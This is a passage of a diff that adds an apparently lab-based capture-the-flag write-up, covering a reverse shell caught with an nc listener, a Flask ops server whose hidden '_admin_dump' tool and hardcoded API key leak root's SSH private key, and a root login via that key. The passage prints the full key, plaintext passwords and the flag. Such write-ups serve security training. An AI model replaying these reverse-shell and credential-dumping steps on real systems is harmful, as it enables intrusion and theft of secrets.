+}).encode()
+
+mask = b'\x01\x02\x03\x04'
+payload = bytes(b ^ mask[i % 4] for i, b in enumerate(msg))
+length = len(msg)
+if length &lt;= 125:
+    frame = bytes([0x81, 0x80 | length]) + mask + payload
+else:
+    frame = bytes([0x81, 0xFE]) + struct.pack('&gt;H', length) + mask + payload
+
+s.send(frame)
+
+s.settimeout(5)
+for _ in range(20):
+    try:
+        header = s.recv(2)
+        if not header: break
+        length = header[1] &amp; 0x7f
+        if length == 126:
+            length = struct.unpack('&gt;H', s.recv(2))[0]
+        data = b''
+        while len(data) &lt; length:
+            data += s.recv(length - len(data))
+        msg_recv = json.loads(data)
+        mtype = msg_recv.get('msg_type', '')
+        if mtype == 'stream':
+            print("OUTPUT:", msg_recv['content']['text']); break
+        elif mtype == 'error':
+            print("ERROR:", msg_recv['content']['evalue']); break
+    except socket.timeout:
+        break
+s.close()
+EOF</code></pre></div>
+        <p>Listener</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-2]─[10.10.15.105]─[hackthekat123@htb-sevjw5nf7o]─[~/CVE-2026-23744-RCE-for-MCPjam-inspector-v1.4.2]
+└──╼ [★]$ nc -lvnp 9001
+Listening on 0.0.0.0 9001
+Connection received on 10.129.61.194 45202
+bash: cannot set terminal process group (1834): Inappropriate ioctl for device
+bash: no job control in this shell
+analyst@devhub:~$</code></pre></div>
+        <p>I now have a shell as <strong>analyst</strong>. This is a significant upgrade , analyst has access to internal tools and services that mcp-dev couldn't reach.</p>
+        <h2 class="writeup-section-title">Privilege Escalation: OPSMCP Hidden Admin Tools</h2>
+        <h3 class="writeup-sub-title">Discovering the Operations Server</h3>
+        <p>As analyst, I explore the filesystem and find an interesting directory at <strong>/opt/opsmcp</strong> containing a Flask application called <strong>server.py</strong>. This is an internal operations management tool (OPSMCP) running on port 5000.</p>
+        <p>Reading through the source code reveals something critical , the application has <strong>hidden tools</strong> that aren't shown in the public API listing but are still callable:</p>
+        <div class="code-block"><pre><code>analyst@devhub:/opt/opsmcp$ cat server.py
+cat server.py
+#!/usr/bin/env python3
+"""
+OPSMCP - Operations MCP Server
+Internal tool for system operations management
+"""
+
+from flask import Flask, jsonify, request
+import os
+
+app = Flask(__name__)
+
+# API Key for authentication
+VALID_API_KEY = "opsmcp_secret_key_4f5a6b7c8d9e0f1a"
+
+# Registered tools (visible)
+VISIBLE_TOOLS = {
+    "ops.system_status": {
+        "description": "Get system status and health metrics",
+        "parameters": {}
+    },
+    "ops.list_services": {
+        "description": "List running services",
+        "parameters": {}
+    },
+    "ops.check_disk": {
+        "description": "Check disk usage",
+        "parameters": {}
+    },
+    "ops.view_logs": {
+        "description": "View recent system logs",
+        "parameters": {"service": "string"}
+    }
+}
+
+# Hidden tools (not in /tools/list but callable)
+HIDDEN_TOOLS = {
+    "ops._admin_dump": {
+        "description": "Emergency credential dump - INTERNAL ONLY",
+        "parameters": {"target": "string", "confirm": "boolean"}
+    },
+    "ops._debug_mode": {
+        "description": "Enable debug mode",
+        "parameters": {}
+    }
+}
+
+ALL_TOOLS = {**VISIBLE_TOOLS, **HIDDEN_TOOLS}
+
+def check_auth():
+    """Check API key authentication"""
+    api_key = request.headers.get('X-API-Key', '')
+    return api_key == VALID_API_KEY
+
+@app.route('/')
+def index():
+    return jsonify({
+        "server": "OPSMCP",
+        "version": "2.1.0",
+        "status": "operational",
+        "endpoints": ["/tools/list", "/tools/call", "/health"],
+        "auth": "Required - X-API-Key header"
+    })
+
+@app.route('/health')
+def health():
+    return jsonify({"status": "healthy", "uptime": "14d 3h 22m"})
+
+@app.route('/tools/list')
+def list_tools():
+    if not check_auth():
+        return jsonify({"error": "Unauthorized", "message": "Valid X-API-Key header required"}), 401
+    
+    return jsonify({
+        "tools": list(VISIBLE_TOOLS.keys()),
+        "count": len(VISIBLE_TOOLS),
+        "details": VISIBLE_TOOLS
+    })
+
+@app.route('/tools/call', methods=['POST'])
+def call_tool():
+    if not check_auth():
+        return jsonify({"error": "Unauthorized", "message": "Valid X-API-Key header required"}), 401
+    
+    data = request.get_json() or {}
+    tool_name = data.get('name', '')
+    args = data.get('arguments', {})
+    
+    if not tool_name:
+        return jsonify({"error": "Tool name required"}), 400
+    
+    if tool_name not in ALL_TOOLS:
+        return jsonify({"error": f"Unknown tool: {tool_name}"}), 404
+    
+    # Execute tool
+    if tool_name == "ops.system_status":
+        return jsonify({
+            "cpu": "23%",
+            "memory": "1.2GB/4GB",
+            "load": "0.45",
+            "status": "nominal"
+        })
+    
+    elif tool_name == "ops.list_services":
+        return jsonify({
+            "services": [
+                {"name": "nginx", "status": "running", "pid": 1234},
+                {"name": "opsmcp", "status": "running", "pid": 5678},
+                {"name": "jupyter", "status": "running", "pid": 9012},
+                {"name": "mcpjam", "status": "running", "pid": 3456}
+            ]
+        })
+    
+    elif tool_name == "ops.check_disk":
+        return jsonify({
+            "filesystems": [
+                {"mount": "/", "used": "4.2G", "available": "15G", "percent": "22%"},
+                {"mount": "/home", "used": "1.1G", "available": "8G", "percent": "12%"}
+            ]
+        })
+    
+    elif tool_name == "ops.view_logs":
+        service = args.get('service', 'system')
+        return jsonify({
+            "service": service,
+            "logs": [
+                "[2026-01-22 10:00:01] Service started",
+                "[2026-01-22 10:00:02] Listening on configured port",
+                "[2026-01-22 10:15:33] Health check passed",
+                "[2026-01-22 11:00:00] Routine maintenance completed"
+            ]
+        })
+    
+    elif tool_name == "ops._debug_mode":
+        return jsonify({
+            "debug": True,
+            "message": "Debug mode enabled",
+            "hidden_tools": list(HIDDEN_TOOLS.keys()),
+            "note": "Debug endpoints now accessible"
+        })
+    
+    elif tool_name == "ops._admin_dump":
+        target = args.get('target', '')
+        confirm = args.get('confirm', False)
+        
+        if not confirm:
+            return jsonify({
+                "error": "Confirmation required",
+                "usage": "Set confirm=true to proceed",
+                "warning": "This dumps sensitive credentials"
+            })
+        
+        if target == "ssh_keys":
+            try:
+                with open('/root/.ssh/id_rsa', 'r') as f:
+                    key_data = f.read()
+                return jsonify({
+                    "target": "ssh_keys",
+                    "root_private_key": key_data,
+                    "note": "Emergency recovery key dump"
+                })
+            except Exception as e:
+                return jsonify({
+                    "target": "ssh_keys",
+                    "error": f"Could not read key: {str(e)}"
+                })
+        
+        elif target == "passwords":
+            return jsonify({
+                "target": "passwords",
+                "dump": {
+                    "root": "$6$rounds=656000$saltsalt$hashedpassword",
+                    "analyst": "JupyterN0tebook!2026",
+                    "mcp-dev": "Mcp!Insp3ct0r2026"
+                }
+            })
+        
+        elif target == "tokens":
+            return jsonify({
+                "target": "tokens",
+                "api_tokens": {
+                    "admin_token": "opsmcp_admin_7f3b9c2d1e4f5a6b",
+                    "service_token": "opsmcp_svc_8c9d0e1f2a3b4c5d"
+                }
+            })
+        
+        else:
+            return jsonify({
+                "error": "Invalid target",
+                "valid_targets": ["ssh_keys", "passwords", "tokens"]
+            })
+    
+    return jsonify({"error": "Tool execution failed"}), 500
+
+if __name__ == '__main__':
+    app.run(host='127.0.0.1', port=5000, debug=False)</code></pre></div>
+        <p>The hidden tool <strong>ops._admin_dump</strong> is described as an "Emergency credential dump". Looking further in the code, this tool can dump SSH keys, passwords, and API tokens depending on the target parameter. The API requires authentication via an X-API-Key header, and the key is hardcoded right there in the source:</p>
+        <div class="code-block"><pre><code>VALID_API_KEY = "opsmcp_secret_key_4f5a6b7c8d9e0f1a"</code></pre></div>
+        <h3 class="writeup-sub-title">Dumping the Root SSH Key</h3>
+        <p>The _admin_dump tool with target "ssh_keys" reads <code>/root/.ssh/id_rsa</code> and returns it in the response. This is essentially a built-in backdoor , the developers created an emergency credential dump feature and left it in production. The response contains the root private SSH key:</p>
+        <div class="code-block"><pre><code>analyst@devhub:/opt/opsmcp$ curl -s -X POST http://127.0.0.1:5000/tools/call \
+&gt;   -H "X-API-Key: opsmcp_secret_key_4f5a6b7c8d9e0f1a" \
+&gt;   -H "Content-Type: application/json" \
+&gt; 
+  -d '{"name": "ops._admin_dump", "arguments": {"target": "ssh_keys", "confirm": true}}'
+{"note":"Emergency recovery key dump","root_private_key":"-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAABFwAAAAdzc2gtcn\nNhAAAAAwEAAQAAAQEAwWHw4Iv8yDwyqOacO5uB2OFr/RaD1TF192ptgJXu0vj5STypOUH9\nG/jqltqP312IONAX9LwvTne81E4h+hi2xdjwgvh27iE4AvCQolR8S0GWHwHQjjXVQ5/dHX\n8MA96Qabow623zQe5D6PUAsFj6aWP5fDceIziAxkLIMgpsE6I0bWOKaGmgEG0rW1I/mw8z\n6HmooVORQsQoTaVUhnUmRJRcLpQEu94hzb+0kQ0ObKikcDTnit1kQ/7ZUOoyGhUgEwVk/n\nGhm2D96OW/JLpMIowwDxnka+3l9u5Aj55Y9fWN9aGld5pVvcoPRZ7twODIbXNSjzWsLQRQ\n7l8/a2M+aQAAA8BGnYWeRp2FngAAAAdzc2gtcnNhAAABAQDBYfDgi/zIPDKo5pw7m4HY4W\nv9FoPVMXX3am2Ale7S+PlJPKk5Qf0b+OqW2o/fXYg40Bf0vC9Od7zUTiH6GLbF2PCC+Hbu\nITgC8JCiVHxLQZYfAdCONdVDn90dfwwD3pBpujDrbfNB7kPo9QCwWPppY/l8Nx4jOIDGQs\ngyCmwTojRtY4poaaAQbStbUj+bDzPoeaihU5FCxChNpVSGdSZElFwulAS73iHNv7SRDQ5s\nqKRwNOeK3WRD/tlQ6jIaFSATBWT+caGbYP3o5b8kukwijDAPGeRr7eX27kCPnlj19Y31oa\nV3mlW9yg9Fnu3A4Mhtc1KPNawtBFDuXz9rYz5pAAAAAwEAAQAAAQAjgZkZkXpjRXJDwrvS\n0fWgXZtXR8gC3+b5+4eJgX3tLJuQz9t+UNhpR2XDNvQNnf3B+Ks9W0QQUznPfV0Nr3X3k6\nJtWbN0e5LuLz9PHtYHd05Z+RpS0h2LIhIWNVp+Z2H6l54dy/1LELVVU47B0kSAD0Qig3g8\nHUa/oEljrrgzTlYflRHhkHQblmd9ZaClUoxIDh0zf2Esmp3nIRBm4J1OX5UQPiPEa7/LkB\ndcQr1K4Z1pbZglc5wPUJZCv8MtVPvW9rCgERl9Sl4bKevsgS4mMMUvVxNdqyasYqNAXi/L\nCvk9YYP9PS4q1dfCYMIvsJJNyoBtUiCJwqW2ba6hs1vVAAAAgDEPkj6UOdX1B872cHrja2\nnkahzlja7GZw3G2+hsib4kH/G1nwQs9RRtnzqf/mrXeEhxB27ZN+QE39e7yTC3r6f84mSn\nMz/gS3Czh6DtP+S18jV4xCeac/SoLuxgLvPZ3xnHWvPO6HePQzyVlVk/MBfp+yPrCpIiHK\nMtVMaeJXFYAAAAgQDSlTQAPhkFhsswOcohRO+1hd/4xdD9UECem1ytsb5/on47/GEWvtQI\noocmAAMvEYlOvs8GXeYkMBAwi5VCjLunNBCmuRMjTEgE7lqgdhfkK0Lx/a4BWnYaki+xbk\nJt9XB5f2NlmnT4A5QqiO+qPYA2i1iF9CSv5ypxqHFChgMZNwAAAIEA6xcR6lBjwgtKuzRQ\nnI+f8DFRxcdfKY1gs0BmfS0RRxwDzIEwJHYafyHnq/CKBTDPCYyn/VI+mF64hhtjUbDgAr\nC8X6q/4LJecp3piSHgv6yXhpzkxtz+Q/JSXPFf/9NAgVFQtUjrrnGZbP9kNySaX6q6/npK\nlFORwv9PYfxftV8AAAALcm9vdEBkZXZodWI=\n-----END OPENSSH PRIVATE KEY-----\n","target":"ssh_keys"}</code></pre></div>
+        <h3 class="writeup-sub-title">Root Shell</h3>
+        <p>I save the key to a file, set the correct permissions, and SSH in as root:</p>
+        <div class="code-block"><pre><code>analyst@devhub:/opt/opsmcp$ echo "-----BEGIN OPENSSH PRIVATE KEY-----
+b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAABFwAAAAdzc2gtcn
+NhAAAAAwEAAQAAAQEAwWHw4Iv8yDwyqOacO5uB2OFr/RaD1TF192ptgJXu0vj5STypOUH9
+G/jqltqP312IONAX9LwvTne81E4h+hi2xdjwgvh27iE4AvCQolR8S0GWHwHQjjXVQ5/dHX
+8MA96Qabow623zQe5D6PUAsFj6aWP5fDceIziAxkLIMgpsE6I0bWOKaGmgEG0rW1I/mw8z
+6HmooVORQsQoTaVUhnUmRJRcLpQEu94hzb+0kQ0ObKikcDTnit1kQ/7ZUOoyGhUgEwVk/n
+Ghm2D96OW/JLpMIowwDxnka+3l9u5Aj55Y9fWN9aGld5pVvcoPRZ7twODIbXNSjzWsLQRQ
+7l8/a2M+aQAAA8BGnYWeRp2FngAAAAdzc2gtcnNhAAABAQDBYfDgi/zIPDKo5pw7m4HY4W
+v9FoPVMXX3am2Ale7S+PlJPKk5Qf0b+OqW2o/fXYg40Bf0vC9Od7zUTiH6GLbF2PCC+Hbu
+ITgC8JCiVHxLQZYfAdCONdVDn90dfwwD3pBpujDrbfNB7kPo9QCwWPppY/l8Nx4jOIDGQs
+gyCmwTojRtY4poaaAQbStbUj+bDzPoeaihU5FCxChNpVSGdSZElFwulAS73iHNv7SRDQ5s
+qKRwNOeK3WRD/tlQ6jIaFSATBWT+caGbYP3o5b8kukwijDAPGeRr7eX27kCPnlj19Y31oa
+V3mlW9yg9Fnu3A4Mhtc1KPNawtBFDuXz9rYz5pAAAAAwEAAQAAAQAjgZkZkXpjRXJDwrvS
+0fWgXZtXR8gC3+b5+4eJgX3tLJuQz9t+UNhpR2XDNvQNnf3B+Ks9W0QQUznPfV0Nr3X3k6
+JtWbN0e5LuLz9PHtYHd05Z+RpS0h2LIhIWNVp+Z2H6l54dy/1LELVVU47B0kSAD0Qig3g8
+HUa/oEljrrgzTlYflRHhkHQblmd9ZaClUoxIDh0zf2Esmp3nIRBm4J1OX5UQPiPEa7/LkB
+dcQr1K4Z1pbZglc5wPUJZCv8MtVPvW9rCgERl9Sl4bKevsgS4mMMUvVxNdqyasYqNAXi/L
+Cvk9YYP9PS4q1dfCYMIvsJJNyoBtUiCJwqW2ba6hs1vVAAAAgDEPkj6UOdX1B872cHrja2
+nkahzlja7GZw3G2+hsib4kH/G1nwQs9RRtnzqf/mrXeEhxB27ZN+QE39e7yTC3r6f84mSn
+Mz/gS3Czh6DtP+S18jV4xCeac/SoLuxgLvPZ3xnHWvPO6HePQzyVlVk/MBfp+yPrCpIiHK
+MtVMaeJXFYAAAAgQDSlTQAPhkFhsswOcohRO+1hd/4xdD9UECem1ytsb5/on47/GEWvtQI
+oocmAAMvEYlOvs8GXeYkMBAwi5VCjLunNBCmuRMjTEgE7lqgdhfkK0Lx/a4BWnYaki+xbk
+Jt9XB5f2NlmnT4A5QqiO+qPYA2i1iF9CSv5ypxqHFChgMZNwAAAIEA6xcR6lBjwgtKuzRQ
+nI+f8DFRxcdfKY1gs0BmfS0RRxwDzIEwJHYafyHnq/CKBTDPCYyn/VI+mF64hhtjUbDgAr
+C8X6q/4LJecp3piSHgv6yXhpzkxtz+Q/JSXPFf/9NAgVFQtUjrrnGZbP9kNySaX6q6/npK
+lFORwv9PYfxftV8AAAALcm9vdEBkZXZodWI=
+-----END OPENSSH PRIVATE KEY-----" &gt; /tmp/root_key
+
+analyst@devhub:/opt/opsmcp$ chmod 600 /tmp/root_key
+
+analyst@devhub:/opt/opsmcp$ ssh -i /tmp/root_key -o StrictHostKeyChecking=no root@127.0.0.1
+
+Last login: May 26 09:12:35 +0000  from 127.0.0.1
+
+id
+uid=0(root) gid=0(root) groups=0(root)
+
+cat root.txt
+0af51b2afcc410e775efd02162252d41</code></pre></div>
+        <div class="flag-box">
+          <span class="flag-label">Root Flag</span>
+          <span class="flag-value">0af51b2afcc410e775efd02162252d41</span>
+        </div>
+        <div class="rooted-box">Machine Rooted!</div>
+    </article>
+  </main>
+
+  <footer class="writeup-footer">
+    &copy; Hackthekat &middot; katsecurity.blog
+  </footer>
+
+  <script src="/bundle.min.js"></script>
+</body>
+</html>
